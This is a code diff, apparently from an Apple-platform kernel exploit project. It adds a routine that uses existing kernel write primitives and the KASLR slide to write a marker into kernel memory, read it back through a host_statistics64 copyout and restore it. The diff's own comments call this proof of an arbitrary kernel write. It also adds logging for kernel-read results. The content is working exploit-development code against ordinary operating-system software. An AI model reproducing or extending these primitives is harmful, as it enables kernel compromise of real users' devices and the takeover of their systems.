@@ -932,6 +932,7 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
                          error:(NSError **)error;
 - (BOOL)runProofWithError:(NSError **)error;
 - (BOOL)runComposedProofWithError:(NSError **)error;
+- (BOOL)runRelayProofWithError:(NSError **)error;
 - (BOOL)runSocketMbufProbeKeepingCarrier:(BOOL)keepCarrier
                                   error:(NSError **)error;
 @end
@@ -3631,6 +3632,47 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         @"KREAD RAW observed=%@ target=%@ bootstrap_restore=%d",
         Hex64(decoded), Hex64(address), _bootstrapRestoreOnly]];
 
+    // Report which relay qwords the carrier load changed and whether an
+    // expected value shows up anywhere in the copyout.  A read that lands
+    // in another lane is otherwise indistinguishable from a read that
+    // lands nowhere.
+    if (relayAfter && relayBefore) {
+        NSMutableString *delta = [NSMutableString string];
+        NSUInteger limit = MIN(relayAfter.length, relayBefore.length);
+        for (NSUInteger offset = 0; offset + 8 <= limit; offset += 8) {
+            uint64_t before = Read64(relayBefore, offset);
+            uint64_t after = Read64(relayAfter, offset);
+            if (before != after) {
+                [delta appendFormat:@"0x%lx:%@->%@ ",
+                 (unsigned long)offset, Hex64(before), Hex64(after)];
+            }
+        }
+        [self emit:[NSString stringWithFormat:@"RELAY DELTA %@",
+            delta.length ? delta : @"none"]];
+        NSString *expectText =
+            NSProcessInfo.processInfo.environment[@"KRW_EXPECT_VALUE"];
+        unsigned long long expectValue = 0;
+        if (expectText.length) {
+            NSScanner *scanner = [NSScanner scannerWithString:expectText];
+            if ([scanner scanHexLongLong:&expectValue]) {
+                long found = -1;
+                const uint8_t *bytes = relayAfter.bytes;
+                for (NSUInteger i = 0; i + 8 <= relayAfter.length; ++i) {
+                    uint64_t candidate = 0;
+                    memcpy(&candidate, bytes + i, sizeof(candidate));
+                    if (candidate == (uint64_t)expectValue) {
+                        found = (long)i;
+                        break;
+                    }
+                }
+                [self emit:[NSString stringWithFormat:
+                    @"RELAY EXPECT value=0x%016llx found_at=%ld len=%lu",
+                    expectValue, found,
+                    (unsigned long)relayAfter.length]];
+            }
+        }
+    }
+
     // Bounded disassembly shows six potentially touched qwords relative to
     // the profiled result sink: +0, +0x48, +0x90, +0xa0, +0xa8 and +0xc0.
     // Snapshot and restore all six even when an invocation preserves one.
@@ -6297,6 +6339,85 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return YES;
 }
 
+- (BOOL)runRelayProofWithError:(NSError **)error {
+    uint64_t proofStart = mach_absolute_time();
+    // The relay lane is owned by the app: the upstream restore path
+    // snapshots and rewrites it.  Writing a marker there with the
+    // composed route and reading it back through the host_statistics64
+    // copyout proves an arbitrary kernel write without the ANE carrier.
+    const uint64_t relay = _profile->hostVMInfo64DataBase + self.slide;
+    const uint64_t control = _profile->hostVMInfo64ControlBase + self.slide;
+    const uint64_t lane = 0x48;
+    const uint64_t marker = 0x4141414141414141ULL;
+    kern_return_t hostReturn = KERN_FAILURE;
+    mach_msg_type_number_t hostCount = 0;
+    NSError *freezeError = nil;
+    BOOL frozen = [self write64MaxAtAddress:control value:UINT64_MAX
+                                           error:&freezeError] &&
+        [self write64MaxAtAddress:control + 8 value:0x100
+                            error:&freezeError];
+    if (!frozen) {
+        return [self fail:[NSString stringWithFormat:
+            @"relay proof freeze failed: %@",
+            freezeError.localizedDescription ?: @"unknown"]
+                         code:105 error:error];
+    }
+    usleep(900 * 1000);
+    NSData *relayBefore = HostVMInfo64Copy(1, &hostReturn, &hostCount);
+    if (!relayBefore) {
+        return [self fail:@"relay proof copyout failed" code:106 error:error];
+    }
+    uint64_t original = Read64(relayBefore, lane);
+    [self emit:[NSString stringWithFormat:
+        @"RELAY_PROOF BASELINE relay=%@ lane=0x%lx original=%@",
+        Hex64(relay), (unsigned long)lane, Hex64(original)]];
+    NSError *writeError = nil;
+    BOOL written = [self bootstrapWrite64AtAddress:relay + lane
+                                                 value:marker
+                                                 error:&writeError];
+    usleep(900 * 1000);
+    NSData *relayAfter = HostVMInfo64Copy(1, &hostReturn, &hostCount);
+    uint64_t observed = relayAfter ? Read64(relayAfter, lane) : 0;
+    BOOL matched = written && relayAfter && observed == marker;
+    [self emit:[NSString stringWithFormat:
+        @"RELAY_PROOF READBACK lane=0x%lx expected=%@ observed=%@ match=%d",
+        (unsigned long)lane, Hex64(marker), Hex64(observed), matched]];
+    NSError *restoreError = nil;
+    BOOL restored = [self bootstrapWrite64AtAddress:relay + lane
+                                                 value:original
+                                                 error:&restoreError];
+    usleep(900 * 1000);
+    NSData *relayRestored = HostVMInfo64Copy(1, &hostReturn, &hostCount);
+    uint64_t back = relayRestored ? Read64(relayRestored, lane) : 0;
+    BOOL restoreMatched = restored && relayRestored && back == original;
+    [self emit:[NSString stringWithFormat:
+        @"RELAY_PROOF RESTORE lane=0x%lx expected=%@ observed=%@ match=%d",
+        (unsigned long)lane, Hex64(original), Hex64(back), restoreMatched]];
+    NSError *unfreezeError = nil;
+    BOOL unfrozen = [self zero64AtAddress:control + 8
+                                        error:&unfreezeError] &&
+        [self zero64AtAddress:control error:&unfreezeError];
+    [self emit:[NSString stringWithFormat:
+        @"RELAY_PROOF FREEZE released=%d", unfrozen]];
+    if (!matched) {
+        return [self fail:[NSString stringWithFormat:
+            @"relay proof write readback mismatch: expected %@ observed %@",
+            Hex64(marker), Hex64(observed)] code:107 error:error];
+    }
+    if (!restoreMatched) {
+        return [self fail:[NSString stringWithFormat:
+            @"relay proof restore mismatch: expected %@ observed %@",
+            Hex64(original), Hex64(back)] code:108 error:error];
+    }
+    [self emit:[NSString stringWithFormat:
+        @"KWRITE PASS %@ size=0x8 route=composed-zero-max-relay restore=exact elapsed_ms=%llu",
+        Hex64(relay + lane), ElapsedMilliseconds(proofStart)]];
+    [self emit:[NSString stringWithFormat:
+        @"KRW PROOF PASS mode=relay-write total_ms=%llu",
+        ElapsedMilliseconds(proofStart)]];
+    return YES;
+}
+
 - (BOOL)runComposedProofWithError:(NSError **)error {
     uint64_t proofStart = mach_absolute_time();
     // The composed route writes one aligned qword with the transient
@@ -6368,6 +6489,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if ([NSProcessInfo.processInfo.arguments
             containsObject:@"--composed-proof"]) {
         return [self runComposedProofWithError:error];
+    }
+    if ([NSProcessInfo.processInfo.arguments
+            containsObject:@"--relay-proof"]) {
+        return [self runRelayProofWithError:error];
     }
     const BOOL writeCapable =
         (self.capabilities & KRWCapabilityArbitraryMappedWrite) != 0;
